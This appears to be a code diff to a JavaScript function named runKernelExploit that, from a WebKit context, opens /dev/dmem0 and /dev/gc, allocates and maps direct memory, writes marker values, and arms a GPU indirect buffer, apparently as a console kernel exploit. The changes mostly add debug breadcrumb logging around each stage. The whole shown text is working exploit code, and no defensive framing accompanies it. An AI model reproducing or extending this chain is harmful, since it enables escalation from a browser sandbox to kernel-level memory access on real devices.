@@ -56,10 +56,19 @@ export async function runKernelExploit(p, chain, log) {
     ? ((v.hi >>> 0).toString(16).padStart(8, "0") + (v.low >>> 0).toString(16).padStart(8, "0"))
     : v.toString(16));
 
+  const bc = (m) => (window.__bc ? window.__bc(m) : Promise.resolve());
+  const crumb = (s) => { try { localStorage.setItem("gcib_crumb", s); } catch (e) {} };
+  let prevCrumb = "";
+  try { prevCrumb = localStorage.getItem("gcib_crumb") || ""; } catch (e) {}
+  if (prevCrumb) say("prev run ended at: " + prevCrumb, "info");
+  await bc("gcib enter");
+
   // ---------- Stage 0: gates ----------
   say("stage0: opening devices");
+  crumb("stage0 pre-dmem-open");
   const dmfd = await sys(SYS_OPEN, p.stringify("/dev/dmem0"), O_RDWR, 0);
   say("/dev/dmem0 fd=" + dmfd + (dmfd < 0 ? " errno=" + (-dmfd) : ""), dmfd < 0 ? "error" : "info");
+  crumb("stage0 dmem-open fd=" + dmfd);
   if (dmfd < 0) throw new Error("dmem0 unreachable from webkit");
 
   const gfd = await sys(SYS_OPEN, p.stringify("/dev/gc"), O_RDWR, 0);
@@ -67,7 +76,8 @@ export async function runKernelExploit(p, chain, log) {
   if (gfd < 0) throw new Error("gc unreachable from webkit");
 
   // ---------- Stage 1: dmem + mappings ----------
-  const allocDmem = async () => {
+  const allocDmem = async (tag) => {
+    await bc(tag + " pre-malloc");
     const req = p.malloc(0x40, 1);
     for (let i = 0; i < 0x40; i += 8) p.write8(req.add32(i), new int64(0, 0));
     p.write8(req.add32(0x00), new int64(0, 0));          // start
@@ -75,31 +85,29 @@ export async function runKernelExploit(p, chain, log) {
     p.write8(req.add32(0x10), new int64(PAGE, 0));       // len
     p.write8(req.add32(0x18), new int64(PAGE, 0));       // align
     p.write4(req.add32(0x20), GARLIC);
-    try { localStorage.setItem("gcib_crumb", "dmem ioctl enter"); } catch (e) {}
+    await bc(tag + " pre-ioctl");
     const r = await sys(SYS_IOCTL, dmfd, DMEM_ALLOC, req);
-    try { localStorage.setItem("gcib_crumb", "dmem ioctl done r=" + r); } catch (e) {}
+    await bc(tag + " post-ioctl r=" + r);
     if (r < 0) return new int64(0xffffffff, 0xffffffff);
-    return p.read8(req);
+    const st = p.read8(req);
+    await bc(tag + " pa=" + hex(st));
+    return st;
   };
 
   say("stage1: dmem allocs");
-  const paCmd = await allocDmem();
-  const paTgt = await allocDmem();
-  const paIo  = await allocDmem();
+  const paCmd = await allocDmem("alloc0");
+  const paTgt = await allocDmem("alloc1");
+  const paIo  = await allocDmem("alloc2");
   say("paCmd=" + hex(paCmd) + " paTgt=" + hex(paTgt) + " paIo=" + hex(paIo));
+  await bc("all pa computed");
   if (paCmd.hi === 0xffffffff && paCmd.low === 0xffffffff)
     throw new Error("dmem alloc failed");
-
-  const crumb = (s) => { try { localStorage.setItem("gcib_crumb", s); } catch (e) {} };
-  let prevCrumb = "";
-  try { prevCrumb = localStorage.getItem("gcib_crumb") || ""; } catch (e) {}
-  if (prevCrumb) say("prev run ended at: " + prevCrumb, "info");
-  crumb("after-dmem-allocs");
 
   try {
     const maddr = chain.syscalls[SYS_MMAP];
     const stub = p.read8(maddr);
     say("SYS_MMAP stub@" + hex(maddr) + " bytes=" + hex(stub));
+    await bc("stub bytes=" + hex(stub));
   } catch (e) {
     say("stub read failed: " + e);
   }
@@ -109,10 +117,10 @@ export async function runKernelExploit(p, chain, log) {
 
   const mapDmem = async (pa, label) => {
     for (const prot of [0x33, PROT_RW]) {
-      crumb("map " + label + " pre-mmap prot=" + prot);
+      await bc(label + " pre-mmap prot=" + prot);
       const va = await chain.syscall(SYS_MMAP, 0, PAGE, prot, MAP_SHARED, dmfd, pa);
-      crumb("map " + label + " post-mmap prot=" + prot + " va=" + hex(va));
       say(label + " mmap prot=0x" + prot.toString(16) + " va=" + hex(va));
+      await bc(label + " post-mmap va=" + hex(va));
       if (!isBadVa(va)) return va;
     }
     return new int64(0xffffffff, 0xffffffff);
@@ -121,11 +129,14 @@ export async function runKernelExploit(p, chain, log) {
   const vaTgt = await mapDmem(paTgt, "tgt");
   const vaIo  = await mapDmem(paIo, "io");
   say("vaCmd=" + hex(vaCmd) + " vaTgt=" + hex(vaTgt) + " vaIo=" + hex(vaIo));
+  await bc("all va done");
   if (isBadVa(vaCmd) || isBadVa(vaTgt) || isBadVa(vaIo))
     throw new Error("mmap failed");
 
   // preset target with a marker so we can detect the write
+  await bc("marker pre-write");
   for (let i = 0; i < 16; i++) p.write4(vaTgt.add32(i * 4), 0xAAAAAAAA);
+  await bc("marker post-write");
 
   // ---------- helpers ----------
   const paNum = (pa) => pa.low >>> 0;
@@ -184,7 +195,9 @@ export async function runKernelExploit(p, chain, log) {
   say("stage2: arming IB with WRITE_DATA magic test");
   const wb = buildWriteBuf();
   loadBuf(wb);
+  await bc("stage2 pre-arm dwords=" + wb.length);
   const armR = await armIB(wb.length);
+  await bc("stage2 post-arm ret=" + armR);
   say("IB arm ret=" + armR + " dwords=" + wb.length, armR === 0 ? "info" : "error");
   if (armR !== 0) throw new Error("IB redirect ioctl failed");
 
